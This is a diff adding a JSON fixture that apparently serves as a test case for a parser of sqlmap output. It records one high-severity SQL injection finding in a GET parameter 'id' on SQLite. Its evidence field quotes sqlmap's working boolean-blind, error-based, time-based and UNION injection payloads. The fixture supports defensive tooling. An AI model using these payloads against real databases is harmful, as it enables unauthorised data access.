@@ -1,0 +1,35 @@
+{
+  "artifacts": [],
+  "credentials": [],
+  "hosts": [],
+  "http": [],
+  "issues": [
+    {
+      "confidence": "certain",
+      "detail": "sqlmap changed this parameter and the database answered to it.",
+      "evidence": "Type: boolean-based blind\nTitle: AND boolean-based blind - WHERE or HAVING clause\nPayload: id=1 AND 4267=4267\nType: error-based\nTitle: SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)\nPayload: id=1 AND 4402=JSON_EXTRACT(CHAR(123,125),CHAR(113,106,118,118,113)||(SELECT (CASE WHEN (4402=4402) THEN 1 ELSE 0 END))||CHAR(113,107,122,118,113))\nType: time-based blind\nTitle: SQLite > 2.0 AND time-based blind (heavy query)\nPayload: id=1 AND 4271=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2))))\nType: UNION query\nTitle: Generic UNION query (NULL) - 1 column\nPayload: id=1 UNION ALL SELECT CHAR(113,106,118,118,113)||CHAR(107,65,75,88,82,102,81,80,106,71,85,70,120,116,108,98,110,88,82,76,86,113,102,98,87,116,79,113,116,112,99,105,86,103,99,89,104,111,80,86)||CHAR(113,107,122,118,113)-- ApFl",
+      "location": null,
+      "reference": null,
+      "severity": "high",
+      "tags": [
+        "sqli"
+      ],
+      "target": null,
+      "title": "SQL injection in the GET parameter id"
+    }
+  ],
+  "parser": "sqlmap_text",
+  "raw_ref": null,
+  "technologies": [
+    {
+      "category": "database",
+      "name": "SQLite",
+      "target": null,
+      "version": null
+    }
+  ],
+  "tls": [],
+  "tool": "t.test",
+  "truncated": false,
+  "warnings": []
+}
